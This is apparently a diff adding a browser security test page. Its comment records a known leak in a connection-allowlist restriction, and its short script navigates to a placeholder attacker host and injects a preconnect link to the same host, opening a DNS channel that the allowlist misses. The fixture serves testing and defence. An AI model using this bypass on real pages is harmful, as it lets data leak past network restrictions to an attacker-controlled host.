@@ -1,0 +1,13 @@
+<!--
+  Known residual leak (see PRECONNECT-LEAK.md): a preconnect added by script while
+  the frame navigates opens a TCP+DNS connection to the attacker host that
+  connection-allowlist: () does not block. No flag body leaves, but the hostname
+  (a DNS-exfiltration channel) is attacker-controlled.
+-->
+<script>
+location.href = '{{ATTACKER}}/navigate';
+const link = document.createElement('link');
+link.rel = 'preconnect';
+link.href = '{{ATTACKER}}';
+document.head.appendChild(link);
+</script>
